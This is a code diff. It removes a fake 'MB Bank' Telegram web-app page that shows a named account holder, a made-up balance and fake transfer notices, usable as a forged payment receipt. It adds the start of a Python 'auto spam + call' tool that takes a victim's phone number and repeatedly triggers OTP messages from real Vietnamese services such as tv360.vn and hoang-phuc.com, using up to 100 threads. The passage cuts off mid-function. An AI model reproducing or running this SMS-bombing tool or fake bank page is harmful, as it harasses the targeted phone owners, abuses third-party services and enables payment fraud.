@@ -1,51 +1,105 @@
-<!DOCTYPE html>
-<html lang="vi">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>MB Bank Pro</title>
-    <script src="https://telegram.org/js/telegram-web-app.js"></script>
-    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
-    <style>
-        :root { --mb-blue: #003399; --mb-gold: #f0c419; }
-        body { font-family: 'Arial', sans-serif; margin: 0; background: #f4f7fa; user-select: none; }
-        .page { display: none; height: 100vh; width: 100vw; position: absolute; }
-        .active { display: block; }
-        #login-page { background: linear-gradient(135deg, #001a4d 0%, #003399 100%); color: white; text-align: center; display: flex; flex-direction: column; justify-content: center; }
-        .login-box { background: rgba(255,255,255,0.1); width: 85%; margin: 0 auto; padding: 30px 20px; border-radius: 20px; backdrop-filter: blur(10px); }
-        .header-home { background: var(--mb-blue); color: white; padding: 40px 20px 60px; border-radius: 0 0 30px 30px; }
-        .card-balance { background: white; width: 90%; margin: -40px auto 20px; border-radius: 20px; padding: 20px; box-shadow: 0 8px 20px rgba(0,0,0,0.1); box-sizing: border-box; }
-        .btn-main { background: var(--mb-blue); color: white; border: none; width: 90%; padding: 16px; border-radius: 30px; font-weight: bold; margin: 20px auto; display: block; }
-    </style>
-</head>
-<body>
-    <div id="login-page" class="page active">
-        <h1 onclick="buffMoney()" style="letter-spacing: 3px;">MB <span style="font-weight: 100; color: var(--mb-gold);">PRIORITY</span></h1>
-        <div class="login-box">
-            <h2 style="margin: 5px 0 25px;">NGUYEN THANH VINH</h2>
-            <button class="btn-main" style="background: #71c9f8; color: var(--mb-blue); width: 100%;" onclick="showPage('home-page')">ĐĂNG NHẬP</button>
-        </div>
-    </div>
-    <div id="home-page" class="page">
-        <div class="header-home"><b>MB BANK</b></div>
-        <div class="card-balance">
-            <p style="color: #888; font-size: 12px;">Số dư khả dụng</p>
-            <h2 id="main-balance" style="color: var(--mb-blue); margin: 0;">87,888,736 VND</h2>
-        </div>
-        <button class="btn-main" onclick="confirmTransfer()">CHUYỂN TIỀN NHANH</button>
-    </div>
-    <script>
-        let tg = window.Telegram.WebApp;
-        let balance = 87888736;
-        function showPage(id) {
-            document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-            document.getElementById(id).classList.add('active');
-        }
-        function confirmTransfer() {
-            balance -= 100000;
-            tg.sendData(`➖ Số tiền: -100,000 VND\n💰 SD cuối: ${balance.toLocaleString()} VND`);
-            tg.close();
-        }
-    </script>
-</body>
-</html>
+import requests, os, time, sys
+from concurrent.futures import ThreadPoolExecutor
+from time import sleep
+xanhla = '\033[1;32m'
+trang = '\033[1;37m'
+do = '\033[1;31m'
+vang = '\033[1;33m'
+xanhnhat = '\033[1;36m'
+def banner():
+    os.system('cls' if os.name == 'nt' else 'clear')
+    banner = f"""
+
+
+ __       __   ______   __    __  __    __        _______    ______  ________ 
+{xanhla}|  \     /  \ /      \ |  \  |  \|  \  |  \      |       \  /      \|        |
+{vang}| $$$\ /  $$$| $$__| $$| $$$\| $$| $$__| $$      | $$  | $$| $$__| $$  | $$   
+{xanhnhat}| $$$$\  $$$$| $$    $$| $$$$\ $$| $$    $$      | $$  | $$| $$    $$  | $$   
+{do}| $$\$$ $$ $$| $$$$$$$$| $$\$$ $$| $$$$$$$$      | $$  | $$| $$$$$$$$  | $$   
+{trang}| $$ \$$$| $$| $$  | $$| $$ \$$$$| $$  | $$      | $$__/ $$| $$  | $$  | $$   
+{xanhnhat}| $$  \$ | $$| $$  | $$| $$  \$$$| $$  | $$      | $$    $$| $$  | $$  | $$   
+ {xanhla}\$$      \$$ \$$   \$$ \$$   \$$ \$$   \$$       \$$$$$$$  \$$   \$$   \$$   
+                                                                              
+                                               
+\033[1;33m╠═══════════════════════════════════════════════════════╣
+\033[1;33m║\033[1;34m▶ BY TOOL : {xanhla}Manh Dat                                   \033[1;33m║
+\033[1;33m║\033[1;34m▶ ZALO : {vang}                                  \033[1;33m║
+\033[1;33m║\033[1;34m▶ FACEBOOK: {vang}   \033[1;33m║
+\033[1;33m║\033[1;34m▶ Mdat: {vang}PHI MANH DAT MODDER                      \033[1;33m║
+\033[1;33m║\033[1;34m▶ \033[1;35mTOOL AUTO SPAM + CALL                                \033[1;33m║
+\033[1;33m╚═══════════════════════════════════════════════════════╝{trang}
+"""
+    for x in banner:
+        sys.stdout.write(x)
+        sys.stdout.flush()
+        sleep(0.00180)
+banner()
+print('─'*50)
+sdt = input(f'DCU NHẬP SỐ ĐIỆN THOẠI =)): ')
+if sdt == '':
+    print(f'Số Này Không Thể Spam !!!')
+    quit()
+spam = int(input(f'DCU SPAM BAO NHIÊU LẦN =)): '))
+delay = float(input(f'DELAY SPAM: '))
+print('─'*50)
+threading = ThreadPoolExecutor(max_workers=int(100))
+def tv360(sdt):
+    headers = {
+        'authority': 'tv360.vn',
+        'accept': 'application/json, text/plain, */*',
+        'accept-language': 'vi-VN,vi;q=0.9,fr-FR;q=0.8,fr;q=0.7,en-US;q=0.6,en;q=0.5,ja;q=0.4',
+        'content-type': 'application/json',
+        'origin': 'https://tv360.vn',
+        'referer': 'https://tv360.vn/login?r=https%3A%2F%2Ftv360.vn%2F',
+        'sec-ch-ua': '"Not_A Brand";v="99", "Google Chrome";v="109", "Chromium";v="109"',
+        'sec-ch-ua-mobile': '?0',
+        'sec-ch-ua-platform': '"Windows"',
+        'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Safari/537.36',
+    }
+    json_data = {
+        'msisdn': sdt,
+    }
+    response = requests.post('https://tv360.vn/public/v1/auth/get-otp-login', headers=headers, json=json_data).json()
+    if response ['errorCode'] == 200:
+        print(f'[BY: Mdat] ~ TV360 SPAM THÀNH CÔNG')
+    else:
+        print(f'[BY: Mdat] ~ TV360 SPAM THẤT BẠI')
+def hoangphuc(sdt):
+    headers = {
+        'authority': 'hoang-phuc.com',
+        'accept': 'application/json, text/javascript, */*; q=0.01',
+        'accept-language': 'vi-VN,vi;q=0.9,fr-FR;q=0.8,fr;q=0.7,en-US;q=0.6,en;q=0.5,ja;q=0.4',
+        'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
+        'origin': 'https://hoang-phuc.com',
+        'referer': 'https://hoang-phuc.com/customer/account/create/',
+        'sec-ch-ua': '"Not_A Brand";v="99", "Google Chrome";v="109", "Chromium";v="109"',
+        'sec-ch-ua-mobile': '?0',
+        'sec-ch-ua-platform': '"Windows"',
+        'sec-fetch-dest': 'empty',
+        'sec-fetch-mode': 'cors',
+        'sec-fetch-site': 'same-origin',
+        'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Safari/537.36',
+        'x-requested-with': 'XMLHttpRequest',
+    }
+    data = {
+        'action_type': '1',
+        'tel': sdt,
+    }
+    response = requests.post('https://hoang-phuc.com/advancedlogin/otp/sendotp/', headers=headers, data=data).json()
+    if response ['success'] == True:
+        print(f'[BY: Mdat] ~ Mdat SPAM THÀNH CÔNG')
+    else:
+        print(f'[BY: Mdat] ~ Mdat SPAM THẤT BẠI')
+# \\ Vui lòng tôn trọng tác giả không xóa//
+# /* Copyright © 27/07/2024 : Developer Chí Mum */
+def fmplus(sdt):
+    headers = {
+        'authority': 'api.fmplus.com.vn',
+        'accept': 'application/json, text/plain, */*',
+        'accept-language': 'vi-VN,vi;q=0.9,fr-FR;q=0.8,fr;q=0.7,en-US;q=0.6,en;q=0.5,ja;q=0.4',
+        'authorization': 'Bearer',
+        'content-type': 'application/json;charset=UTF-8',
+        'origin': 'https://www.fm.com.vn',
+        'referer': 'https://www.fm.com.vn/',
+        'sec-ch-ua': '"Not_A Brand";v="99", "Google Chrome";v="109", "Chromium";v="109"',
+        'sec-ch-u
